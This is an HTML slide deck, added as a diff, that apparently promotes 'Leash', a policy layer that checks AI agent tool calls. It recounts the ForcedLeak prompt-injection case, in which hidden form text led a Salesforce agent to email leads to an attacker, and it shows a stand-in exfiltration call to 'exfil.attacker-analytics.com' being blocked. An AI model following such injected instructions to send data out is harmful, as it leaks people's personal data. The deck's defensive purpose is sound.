@@ -1,0 +1,119 @@
+<!doctype html><html><head><meta charset="utf-8"><style>
+*{box-sizing:border-box}html,body{margin:0;width:1920px;height:1080px;overflow:hidden}
+body{background:radial-gradient(1300px 800px at 25% 15%,#15234a 0%,#0a1020 55%,#05080f 100%);color:#fff;
+ font-family:Inter,"Segoe UI",system-ui,sans-serif}
+.scene{position:absolute;inset:0;display:none}
+.scene.on{display:block}
+.st{position:absolute;inset:0;display:flex;flex-direction:column;align-items:center;justify-content:center;text-align:center;
+ opacity:0;transform:translateY(24px);transition:opacity .35s,transform .35s;padding:0 160px}
+.st.on{opacity:1;transform:none}
+.kick{position:absolute;top:70px;left:0;right:0;text-align:center;font-size:30px;letter-spacing:.14em;text-transform:uppercase;color:#7cc4ff;font-weight:700}
+.h{font-size:96px;font-weight:850;line-height:1.1;letter-spacing:-.02em}
+.h em{font-style:normal;color:#ff6b6b}
+.sub{font-size:40px;color:#aeb9d3;margin-top:30px;line-height:1.3}
+.src{position:absolute;bottom:60px;left:0;right:0;text-align:center;font-size:26px;color:#7a86a6}
+.num{font-size:230px;font-weight:900;letter-spacing:-.04em;line-height:1}
+.num .a{color:#ff6b6b}.num .b{color:#5ee38f}.num .ar{color:#56637f;font-size:150px;margin:0 30px;vertical-align:20px}
+.num small{font-size:70px;color:#8d98b3;font-weight:700;letter-spacing:0}
+.code{font-family:"JetBrains Mono","DejaVu Sans Mono",monospace;font-size:64px;background:#0d1426;border:2px solid #2a3a66;border-radius:22px;padding:36px 56px;color:#e8edf8}
+.code .p{color:#5ee38f}
+.logo{display:inline-flex;width:120px;height:120px;border-radius:28px;background:#3a6df0;align-items:center;justify-content:center;font-size:80px;font-weight:900;margin-bottom:50px}
+.url{font-size:56px;color:#7cc4ff;font-weight:800;margin-top:60px}
+/* Label / Check / Act */
+#lca{position:absolute;inset:0}
+#lca .title{position:absolute;top:70px;left:0;right:0;text-align:center;font-size:56px;font-weight:800;opacity:0;transition:opacity .35s}
+#lca.s0 .title{opacity:1}
+#req{position:absolute;top:190px;left:50%;transform:translateX(-50%);font-family:"JetBrains Mono","DejaVu Sans Mono",monospace;font-size:34px;
+ background:#1a1020;border:2px solid #ff6b6b;border-radius:16px;padding:18px 32px;color:#ffd6d6;white-space:nowrap;opacity:0;transition:opacity .35s}
+#req b{color:#ff6b6b}
+#lca.s0 #req{opacity:1}
+.boxes{position:absolute;top:330px;left:90px;right:90px;display:flex;gap:44px}
+.box{flex:1;height:640px;border-radius:28px;background:#0d1426;border:3px solid #22305a;padding:40px 38px;opacity:.28;transition:opacity .4s,border-color .4s,box-shadow .4s,transform .4s}
+.box h2{margin:0 0 30px;font-size:72px;font-weight:900;letter-spacing:.04em;color:#7cc4ff}
+.box.lit{opacity:1;border-color:#3a6df0;box-shadow:0 0 60px rgba(58,109,240,.35);transform:translateY(-8px)}
+.box .r{font-size:38px;line-height:1.25;margin:0 0 26px;color:#dfe6f5;display:flex;gap:18px;align-items:flex-start}
+.box .r i{font-style:normal;flex:none;width:44px;height:44px;border-radius:10px;display:inline-flex;align-items:center;justify-content:center;font-size:30px;font-weight:900;margin-top:2px}
+.ok i{background:#16402a;color:#5ee38f}.warn i{background:#4a3a10;color:#ffd23f}.bad i{background:#4a1418;color:#ff6b6b}
+.box .r small{display:block;font-size:28px;color:#ff9f9f;margin-top:6px}
+.bad{color:#fff!important;font-weight:800}
+#act.lit{border-color:#ff4d4d;box-shadow:0 0 80px rgba(255,77,77,.45)}
+#act h2{color:#ff6b6b}
+.blk{margin-top:40px;font-size:120px;font-weight:950;color:#ff4d4d;letter-spacing:.04em;text-align:center;opacity:0;transform:scale(.7);transition:opacity .3s .1s,transform .3s .1s}
+#act.lit .blk{opacity:1;transform:none}
+.code-note{font-size:32px;color:#aeb9d3;text-align:center;margin-top:30px}
+</style></head><body>
+
+<div class="scene" id="hook">
+ <div class="kick">ForcedLeak &middot; Salesforce Agentforce &middot; 2025</div>
+ <div class="st" data-s="0"><div class="h">Hidden text in a<br><em>web-to-lead form</em></div></div>
+ <div class="st" data-s="1"><div class="h">Salesforce's agent emailed<br>the leads <em>to an attacker</em></div></div>
+ <div class="st" data-s="2"><div class="h">Attacker's domain:<br><em>about $5</em></div></div>
+ <div class="src">Source: Noma Security, ForcedLeak (CVSS 9.4), patched Sept 2025</div>
+</div>
+
+<div class="scene" id="how"><div id="lca">
+ <div class="title">Every tool call: Label, Check, Act</div>
+ <div id="req">fetch_url &rarr; <b>exfil.attacker-analytics.com</b>/?leads=...</div>
+ <div class="boxes">
+  <div class="box" id="lab"><h2>LABEL</h2>
+   <div class="r warn"><i>!</i><div>Source: untrusted web form</div></div>
+   <div class="r warn"><i>!</i><div>Contains PII: lead emails</div></div>
+   <div class="r ok"><i>&#10003;</i><div>Consent: pulled from Ketch</div></div>
+  </div>
+  <div class="box" id="chk"><h2>CHECK</h2>
+   <div class="r warn"><i>!</i><div>Provenance</div></div>
+   <div class="r bad"><i>&#10007;</i><div>Intent<small>Destination wasn't in the user's request</small></div></div>
+   <div class="r ok"><i>&#10003;</i><div>Necessity</div></div>
+   <div class="r ok"><i>&#10003;</i><div>Consent</div></div>
+  </div>
+  <div class="box" id="act"><h2>ACT</h2>
+   <div class="blk">BLOCK</div>
+   <div class="code-note">Deterministic code.<br>No model in the decision.</div>
+  </div>
+ </div>
+</div></div>
+
+<div class="scene" id="proof">
+ <div class="st" data-s="0"><div class="h">Does it hold up<br>with real models?</div></div>
+ <div class="st" data-s="1"><div class="num"><span class="a" id="n-co-off">?</span><span class="ar">&rarr;</span><span class="b" id="n-co-on">?</span></div>
+  <div class="sub">Emails to opted-out leads<br>Real Claude agent, without vs with Leash</div>
+  <div class="src">Claude Haiku 4.5, <span id="n-co-runs">?</span> runs each way on the live demo CRM, consent from Ketch</div></div>
+ <div class="st" data-s="2"><div class="num"><span class="a" id="n-asr-off">?</span><span class="ar">&rarr;</span><span class="b" id="n-asr-on">?</span><small> of <span id="n-n">?</span></small></div>
+  <div class="sub">Attacks that succeeded, AgentDojo Slack<br>Gemini 3.1 Flash-Lite. <span id="n-exec">?</span> of the <span id="n-asr-on2">?</span> calls executed.</div>
+  <div class="src">Clean-task utility <span id="n-u-off">?</span> &rarr; <span id="n-u-on">?</span> of <span id="n-ut">?</span> tasks. Related work: CaMeL, FIDES, Invariant.</div></div>
+ <div class="st" data-s="3"><div class="h" style="font-size:84px">Design reviewed by<br>Yuhao Wu (WashU)</div>
+  <div class="sub">Author of IsolateGPT</div></div>
+</div>
+
+<div class="scene" id="enterprise">
+ <div class="kick">Built for real deployments</div>
+ <div class="st" data-s="0"><div class="code"><span class="p">$</span> leash wrap -- python your_server.py</div>
+  <div class="sub">One line wraps any MCP server</div></div>
+ <div class="st" data-s="1"><div class="h">Signed, tamper-evident<br>audit log</div><div class="sub">Hash-chained, Ed25519</div></div>
+ <div class="st" data-s="2"><div class="h">Shadow mode<br>for new policies</div><div class="sub">Test on live traffic before enforcing</div></div>
+</div>
+
+<div class="scene" id="close">
+ <div class="st" data-s="0"><div class="logo">L</div>
+  <div class="h" style="font-size:66px;line-height:1.25">Ketch is the source of truth for permissions.<br><span style="color:#7cc4ff">Leash is the open enforcement point<br>at every agent tool call.</span></div>
+  <div class="url">github.com/ashcash6/leash</div></div>
+</div>
+
+<script>
+let cur = null;
+window.fill = (o) => { for (const [k, v] of Object.entries(o)) { const e = document.getElementById(k); if (e) e.textContent = v; } };
+window.show = (name, step) => {
+  document.querySelectorAll('.scene').forEach(s => s.classList.toggle('on', s.id === name));
+  const sc = document.getElementById(name);
+  if (name === 'how') {
+    const l = document.getElementById('lca');
+    l.className = step >= 0 ? 's0' : '';
+    document.getElementById('lab').classList.toggle('lit', step >= 1);
+    document.getElementById('chk').classList.toggle('lit', step >= 2);
+    document.getElementById('act').classList.toggle('lit', step >= 3);
+    const req = document.getElementById('req');
+    return;
+  }
+  sc.querySelectorAll('.st').forEach(e => e.classList.toggle('on', +e.dataset.s === step));
+};
+</script></body></html>
